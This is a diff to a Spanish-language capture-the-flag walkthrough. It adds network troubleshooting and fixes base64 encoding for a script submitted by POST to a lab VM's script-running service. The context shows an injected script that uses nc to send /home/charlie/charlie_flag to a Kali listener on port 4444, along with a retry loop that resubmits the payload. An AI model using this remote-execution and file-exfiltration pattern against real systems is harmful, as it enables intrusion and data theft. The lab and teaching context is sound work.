@@ -87,6 +87,23 @@ está escuchando — no es que se cuelgue):
 nc -u -l -p 4444
 ```
 
+**Antes de subir nada**, si venís con `ReadTimeout`/`ConnectTimeout` alternados (no siempre el
+mismo error), puede ser que el problema no sea el script sino la conexión TCP de `httpx` contra
+el puerto 80 de la VM. Confirmá IP/ruta y conectividad real:
+
+```bash
+ip -br -4 addr
+ip route get 10.168.192.7
+nc -vz -w 3 10.168.192.7 80
+```
+
+- `ip route get` te tiene que mostrar `src 10.168.192.2` (tu `KALI_IP` real) — si da otra IP,
+  reemplazala en todos los `ex.sh` de este archivo.
+- Si `nc -vz` conecta (`succeeded!` / `open`), hay comunicación HTTP con la VM y el problema está
+  del lado del servicio que ejecuta el script en la VM (puede tardar/reiniciar intermitentemente —
+  reintentar varias veces seguidas). Si da timeout, el problema es de red/ruta antes de llegar a
+  mandar el script, no del script en sí.
+
 📍 **En otra pestaña**, con el listener de arriba ya corriendo:
 
 ```bash
@@ -97,7 +114,7 @@ KALI_PORT=4444
 nc -u -w 3 "$KALI_IP" "$KALI_PORT" < /home/charlie/charlie_flag
 EOF
 
-httpx -m POST -d user 'charlie' -d script "$(base64 ex.sh)" http://10.168.192.7:80
+httpx -m POST -d user 'charlie' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
 ```
 
 > Si con el listener confirmado corriendo (`sudo lsof -i :4444` muestra el proceso `nc` ahí) esto
@@ -120,7 +137,21 @@ httpx -m POST -d user 'charlie' -d script "$(base64 ex.sh)" http://10.168.192.7:
 > PY
 > EOF
 >
-> httpx -m POST -d user 'charlie' -d script "$(base64 ex.sh)" http://10.168.192.7:80
+> httpx -m POST -d user 'charlie' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
+> ```
+>
+> También agregá `-w0` a `base64` (sin eso puede meter saltos de línea en el valor del form y
+> romper el POST). Si después de confirmar IP/ruta/conectividad y usar `-w0` seguís alternando
+> `ReadTimeout`/`ConnectTimeout`, probablemente no es nada que puedas arreglar desde Kali — es el
+> servicio de la VM que ejecuta los scripts colgándose/reiniciando intermitentemente. Reintentar
+> en loop suele destrabarlo:
+>
+> ```bash
+> for i in 1 2 3 4 5; do
+>   httpx -m POST -d user 'charlie' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80 && break
+>   echo "intento $i fallo, reintentando en 3s..."
+>   sleep 3
+> done
 > ```
 
 ---
